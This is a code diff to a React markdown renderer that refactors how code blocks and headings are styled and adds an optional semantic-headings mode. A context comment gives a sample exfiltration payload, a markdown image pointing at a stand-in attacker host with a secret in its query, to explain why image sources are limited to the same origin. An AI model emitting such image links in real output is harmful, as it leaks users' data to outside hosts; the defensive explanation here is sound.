@@ -1,10 +1,38 @@
 "use client";
 
+import { type ComponentPropsWithoutRef, createContext, useContext } from "react";
+
 import { ImageOff } from "lucide-react";
-import ReactMarkdown, { type Components } from "react-markdown";
+import ReactMarkdown, { type Components, type ExtraProps } from "react-markdown";
 import remarkGfm from "remark-gfm";
 
 import { httpHref } from "@/lib/http-href";
+
+const PreContext = createContext(false);
+
+function MarkdownPre({ node, children, ...p }: ComponentPropsWithoutRef<"pre"> & ExtraProps) {
+  return (
+    <PreContext.Provider value={true}>
+      <pre className="my-1.5 overflow-auto rounded-md bg-muted/70 p-2.5 text-xs leading-relaxed" {...p}>
+        {children}
+      </pre>
+    </PreContext.Provider>
+  );
+}
+
+function MarkdownCode({ node, className, children, ...rest }: ComponentPropsWithoutRef<"code"> & ExtraProps) {
+  const inPre = useContext(PreContext);
+  const block = inPre || /language-/.test(className || "");
+  return block ? (
+    <code className={className ? `block font-mono text-xs ${className}` : "block font-mono text-xs"} {...rest}>
+      {children}
+    </code>
+  ) : (
+    <code className="break-all rounded bg-muted px-1 py-0.5 font-mono text-[0.85em]" {...rest}>
+      {children}
+    </code>
+  );
+}
 
 // Images in agent and target text are fetched by the operator's browser as soon as
 // they render, so ![x](https://attacker.example/?d=secret) would leak data without
@@ -39,11 +67,7 @@ export function sameOriginImageSrc(src: string | undefined, origin: string | und
 
 // Tailwind-styled element overrides (no typography plugin in this project, so we
 // style each element). `node` is stripped — it's not a valid DOM attribute.
-const components: Components = {
-  h1: ({ node, ...p }) => <div className="mt-2.5 text-base font-semibold" {...p} />,
-  h2: ({ node, ...p }) => <div className="mt-2 text-sm font-semibold" {...p} />,
-  h3: ({ node, ...p }) => <div className="mt-1.5 text-sm font-medium text-foreground/90" {...p} />,
-  h4: ({ node, ...p }) => <div className="mt-1.5 text-sm font-medium text-foreground/90" {...p} />,
+const documentComponents: Components = {
   p: ({ node, ...p }) => <p className="leading-relaxed" {...p} />,
   ul: ({ node, ...p }) => <ul className="my-1 list-disc space-y-0.5 pl-5" {...p} />,
   ol: ({ node, ...p }) => <ol className="my-1 list-decimal space-y-0.5 pl-5" {...p} />,
@@ -80,21 +104,8 @@ const components: Components = {
   blockquote: ({ node, ...p }) => (
     <blockquote className="my-1 border-l-2 border-border pl-2.5 text-muted-foreground" {...p} />
   ),
-  pre: ({ node, ...p }) => (
-    <pre className="my-1.5 overflow-auto rounded-md bg-muted/70 p-2.5 text-xs leading-relaxed" {...p} />
-  ),
-  code: ({ node, className, children, ...rest }) => {
-    const block = /language-/.test(className || "");
-    return block ? (
-      <code className={"font-mono text-xs " + (className || "")} {...rest}>
-        {children}
-      </code>
-    ) : (
-      <code className="break-all rounded bg-muted px-1 py-0.5 font-mono text-[0.85em]" {...rest}>
-        {children}
-      </code>
-    );
-  },
+  pre: MarkdownPre,
+  code: MarkdownCode,
   table: ({ node, ...p }) => (
     <div className="my-1.5 overflow-x-auto">
       <table className="w-full border-collapse text-xs" {...p} />
@@ -104,10 +115,18 @@ const components: Components = {
   td: ({ node, ...p }) => <td className="border border-border px-2 py-1 align-top" {...p} />,
 };
 
-export function Markdown({ text }: { text: string }) {
+const components: Components = {
+  ...documentComponents,
+  h1: ({ node, ...p }) => <div className="mt-2.5 text-base font-semibold" {...p} />,
+  h2: ({ node, ...p }) => <div className="mt-2 text-sm font-semibold" {...p} />,
+  h3: ({ node, ...p }) => <div className="mt-1.5 text-sm font-medium text-foreground/90" {...p} />,
+  h4: ({ node, ...p }) => <div className="mt-1.5 text-sm font-medium text-foreground/90" {...p} />,
+};
+
+export function Markdown({ text, semanticHeadings = false }: { text: string; semanticHeadings?: boolean }) {
   return (
     <div className="min-w-0 space-y-1.5 text-sm [&>*:first-child]:mt-0">
-      <ReactMarkdown remarkPlugins={[remarkGfm]} components={components}>
+      <ReactMarkdown remarkPlugins={[remarkGfm]} components={semanticHeadings ? documentComponents : components}>
         {text}
       </ReactMarkdown>
     </div>
